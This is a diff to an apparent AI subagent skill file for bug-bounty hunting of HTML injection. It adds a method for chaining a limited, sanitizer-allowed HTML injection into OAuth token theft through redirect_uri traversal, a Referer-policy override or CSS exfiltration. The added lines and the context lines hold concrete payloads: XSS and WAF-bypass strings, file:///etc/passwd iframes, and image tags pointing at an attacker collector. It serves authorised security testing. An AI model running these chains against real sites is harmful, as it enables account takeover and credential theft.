@@ -1,5 +1,5 @@
 ---
-description: "Hunt HTML Injection — user-supplied input is rendered as raw HTML in the response without sanitisation, allowing an attacker to inject arbitrary HTML tags (but not necessarily JavaScript). Lower severity than XSS but enables phishing, UI manipulation, and credential harvesting via injected forms. Use when testing text-display surfaces (search results, profile fields, comments, error messages, feedback forms). For markup that executes JavaScript, escalate to hunt-xss."
+description: "Hunt HTML Injection — user-supplied input is rendered as raw HTML in the response without sanitisation, allowing an attacker to inject arbitrary HTML tags (but not necessarily JavaScript). Lower severity than XSS but enables phishing, UI manipulation, and credential harvesting via injected forms. Use when testing text-display surfaces (search results, profile fields, comments, error messages, feedback forms). For markup that executes JavaScript, escalate to hunt-xss. Also hunt limited-HTMLi landing pads — a page whose sanitizer keeps only <img>/<style>/<meta> (DOMPurify over-trust) that can be reached with an OAuth/SSO code/token in the URL leaks it via Referer (referrerpolicy override, Link response header) or CSS exfil; chain to hunt-oauth for the token exchange."
 mode: subagent
 permission:
   read: allow
@@ -149,6 +149,7 @@ HTML injection (CWE-80) is structure influence: the injected bytes change the DO
 - **Third-party embed forms** — Marketo/Greenhouse/Typeform whose responses are re-rendered as lead emails/webhooks; the sanitizer gap lives in the vendor pipeline the host can't patch (#220009).
 - **Subdomains / low-trust hosts** — a single reflectable param on a stale subdomain → cross-host phishing (DoD #874228).
 - **SPA UI components** — `dangerouslySetInnerHTML` (react-admin CVE-2023-25572), search UIs reflecting entity display names (Nextcloud CVE-2023-48301).
+- **Limited-HTMLi landing pads for auth flows** — pages whose sanitizer keeps only `<img>`/`<style>`/`<meta>` (DOMPurify over-trust: "it can't run script"). Divert/register an OAuth/SSO `redirect_uri` onto them with `code`/`token` still in the URL — the structure influence that looks like "just HTML" becomes token theft via Referer (needs `referrerpolicy="unsafe-url"` — attribute or `Link` response header) or CSS exfil (stealingoauthtoken / cssdata lineage; cross-ref hunt-oauth, hunt-xs-leak).
 
 ## Attack Surface Signals
 
@@ -161,6 +162,8 @@ HTML injection (CWE-80) is structure influence: the injected bytes change the DO
 - Stored-then-rendered-elsewhere data: account names, project/circle names, review/comment bodies, request-form fields feeding confirmation emails.
 - Framework tells: `{{ }}`/`{% raw %}` (Jinja2/Twig/Django), `${}` (Handlebars), `v-html`/`{{{ }}}` (Vue/Mustache), `dangerouslySetInnerHTML` (React), `innerHTML=`/`insertAdjacentHTML`/`outerHTML` in JS bundles.
 - Rich-text APIs (Markdown/HTML/BBCode) — the conversion layer is a classic sanitizer gap: validated as Markdown, re-rendered as HTML without re-validation.
+- **Sanitizer-with-allowlist reflections** — DOMPurify/bleach profiles keeping exactly `<img>`, `<style>`, `<meta>` (no attrs or a subset): treat as a deliberate limited-HTMLi surface, not a defense. Probe WHICH attributes survive (`src`, `referrerpolicy`, `style`, handlers) — the attribute set decides the leak channel.
+- **Auth-flow landing surfaces** — pages reachable via `redirect_uri`, `?next=`, `return_to` that reflect query params: if limited HTMLi lands there with a token in the URL, chain to hunt-oauth (Referer-policy override / CSS exfil) rather than reporting structure-only.
 
 ## Step-by-Step Hunting Methodology
 
@@ -208,6 +211,15 @@ Run the structural probes through the Gate 0 checklist (below). Only findings th
 - UI redress: `<base href=...>` rewriting relative links; `<img>`/`<link>` exfil of page-local tokens/CSRF values.
 - Hygiene: render redirects only on clearly-labeled attacker pages; never deploy a live credential harvester against real users. For email sinks use a benign-but-structural payload (an `<img>` loading your listener).
 
+### Phase 4b — Chain to auth-token leakage (OAuth/SSO diversion)
+
+When the limited-HTMLi page is reachable inside an auth flow — or via a lenient `redirect_uri` validator that only checks the domain (`https://legit.com/callback/../page?param=...`; provider ladder: Google rejects any change, some allow a trailing slash, some validate domain only):
+
+1. Land the victim on it with `code`/`token`/`state` still in the URL (redirect_uri traversal, or flow disruption through an alternate path).
+2. Attempt exfil with the injected `<img src=//you>` ALONE — expect the **negative result**: the default policy sends only the origin `Referer` (no token). Record it; origin-only leakage is not impact.
+3. Escalate the leak channel, in order: inject `referrerpolicy="unsafe-url"` if attributes survive → else check whether a response `Link` header can carry it (`<https://you/log>; rel="preload"; as="image"; referrerpolicy="unsafe-url"` — Chrome resolves `Link` on sub-resource requests as intentional behavior and applies the policy to the follow-up) → else `<style>` CSS-exfil chain if style survives (hunt-xs-leak).
+4. Confirm the full URL (including `code=`) arrived at your collector, then hand off to hunt-oauth for the code-exchange step (Gate 0: the exchange is what makes it ATO).
+
 ### Phase 5 — Chain to XSS where scripting is possible
 
 Where no CSP blocks inline script, escalate the structure probe to classic reflected XSS (`"><svg onload=...>`, `"><img src=x onerror=...>`, `</script><script>...`). Where a WAF is present, use the WAF-bypass payload library — canonical example #743345: `"><svg height="1000" width="1000" onauxclick=confirm`12233`> <circle .../> </svg>`.
@@ -245,6 +257,14 @@ autofocus onfocus="..."               attribute-event chain (onauxclick/onmouseo
 <a href=...> and <style>/<div style="background:url(...)">
 ```
 
+Limited-HTMLi capability ladder (test rungs top-down; each rung names the leak channel it enables — stealingoauthtoken lineage):
+
+- **`<meta>` + `<img>` only** → bare img fetch sends the ORIGIN-only Referer under the default policy: no token leak (the documented dead end — do not report origin-only leakage as impact).
+- **DOMPurified `<img>` + `referrerpolicy` attribute** → inject `referrerpolicy="unsafe-url"` on the element → full Referer including URL-borne `code`/`token`.
+- **DOMPurified `<style>` only** → CSS exfil chain (sequential `@import` + `html:has(...)` matchers — hunt-xs-leak owns the technique).
+- **Control of `<img src>`** (rare per source) or a **`Link` preload response header** on the fetched resource (`<https://you/log>; rel="preload"; as="image"; referrerpolicy="unsafe-url"`) → Chrome resolves `Link` on sub-resource requests as intentional behavior and applies the policy → the follow-up request to your logger carries the full URL incl. token.
+- **DOMPurified `<img>` with no attributes** → same chain as above when you can influence the response headers; otherwise it collapses to rung 1.
+
 Vectors per context:
 
 - **HTML body (text node):** `<b>X</b>`/`<h1>X</h1>` for structure proof; `<iframe>`, `<form>`, `<meta refresh>` for impact.
@@ -281,6 +301,7 @@ Multipass probes for stored sinks: after storing `<b>probe</b>`, re-fetch throug
 - **No server-side rendering of third-party form output** — Marketo-style embed forms accept HTML; the lead email re-renders it without sanitization (#220009).
 - **`dangerouslySetInnerHTML`/raw HTML helpers** in client-side apps: `v-html`, `innerHTML`, `insertAdjacentHTML`, `outerHTML`, `DOMPurify.sanitize` with an unsafe config.
 - **Reflected parameters with no output filtering at all** — search/query/show params echoed verbatim (Mars #2587101, #2061049).
+- **Over-trust of "limited HTMLi" sanitizer profiles** — a DOMPurify config that permits only `<img>`/`<style>`/`<meta>` is treated as safe-by-design ("no script possible"), so the page is reused as an auth-flow landing pad with `code`/`token` in the URL. The sanitizer did its job (no XSS); the leak is Referer/CSS-driven — the profile itself is the attack surface, and companies over-trust it (stealingoauthtoken capability ladder).
 
 Root-cause decomposition: (1) Is the data interpolated raw or encoded with the wrong context? (2) Which layer sanitizes, and does it run on every render path? (3) Is the value written once but read through multiple renderers? (4) Is a client-side-only check the only gate?
 
@@ -303,6 +324,7 @@ Work top-down: simplest structural payload first, layer bypasses only when the t
 9. **WAF bypass for XSS escalation** — #743345 canonical: `"><svg height="1000" width="1000" onauxclick=confirm`12233`> <circle .../> </svg>` (uses `onauxclick`, an uncommon event WAF rules miss, plus wrapped-identifier argument form).
 10. **Renderer-targeted payloads** — for PDF/headless exporters, alternate `file:` forms (`file:`, `file:///etc/passwd`, `%00` prefixes, URL-encoded paths); test `javascript:` in `<a>`/`<iframe>` for engines that execute script (headless Chrome) = XSS-grade escalation inside the export engine.
 11. **Protocol-relative and scheme tricks** — `//` (scheme-relative) reuses the page's scheme; `data:text/html,...` for self-contained payloads. Some URI-filters allow `data:`/`//` while blocking `http://`.
+12. **Safe-by-default referrer is the false lead** — a bare `<img src=//you>` fetch sends only the origin `Referer`, so URL-borne secrets do NOT leak; never report it as impact. Override the policy: inject `referrerpolicy="unsafe-url"` where attributes survive; or rely on a `Link` preload response header (`rel="preload"; as="image"; referrerpolicy="unsafe-url"`, which Chrome applies to sub-resource requests); or pivot to `<style>` CSS exfil when style survives and attributes do not.
 
 ## Gate 0 Validation
 
@@ -343,6 +365,9 @@ Work top-down: simplest structural payload first, layer bypasses only when the t
 - **#220009** — HackerOne: Marketo form input-sanitization failure → HTML execution in lead emails.
 - **#2061049** — Mars: "Html injection"; `show` parameter reflects HTML; malicious-link redirect (phishing); Medium.
 
+**Public research (non-H1):**
+- **Stealing oAuth Token via Referrer Policy Override** — Omid Rezaei, Voorivex (blog.voorivex.team/leaking-oauth-token-via-referrer-leakage) — the limited-HTMLi capability ladder and the flow-diversion prerequisite for token leakage: DOMPurify over-trust keeps `<img>`/`<style>`/`<meta>`; default policy sends origin-only Referer (dead end); `referrerpolicy="unsafe-url"` (attribute) or a `Link` preload response header (Chrome applies it to sub-resource requests) delivers the full URL incl. the OAuth code; `redirect_uri=.../callback/../page?param=` shape + provider leniency ladder; 2 ATOs plus several in-exploitable placements on the shared test-bed. Chains to hunt-oauth (exchange) and hunt-xs-leak (style rung).
+
 Verified CVEs:
 
 - **CVE-2025-66514** — Nextcloud Mail stored HTML injection in the subject text (from #3357036).
@@ -373,6 +398,7 @@ Before logging a finding, spawn a dedicated subagent to independently confirm ex
 - **`hunt-ssrf`** — PDF/headless renderers that resolve `<img src=http://...>`/`<link href=...>` are internal-network clients. Chain: HTML injection in PDF export → SSRF → internal service / metadata.
 - **`hunt-lfi`** — `file://` frames/images in server-side renderers give LFI. Chain: HTML injection → `<iframe src=file:///etc/passwd>` → file disclosure (Visma #809819 pattern).
 - **`hunt-open-redirect`** — injected `<meta refresh>`/`<a href>`/`<base>` are redirect primitives usable for phishing. Chain to OAuth token theft.
+- **`hunt-oauth`** — the consumer of a token-bearing landing pad: divert the OAuth/SSO flow onto your limited-HTMLi page (`redirect_uri` traversal `.../callback/../page?param=` or flow disruption), leak `code`/`token` via Referer-policy override (attribute / `Link` response header) or CSS exfil, then exchange the code. Chain: limited HTMLi → Referer/CSS token leak → ATO (their Root Cause 23 / Scenario 11).
 - **`hunt-clickjacking`** — injected fake-action buttons/forms on pages lacking frame protection; chain for UI redress.
 - **`triage-validation`** — Apply the Structure Gate: text echo (even of `<b>`) is NOT HTML injection unless the renderer parses it. Require a rendered DOM/email/PDF artifact, not just response reflection.
 
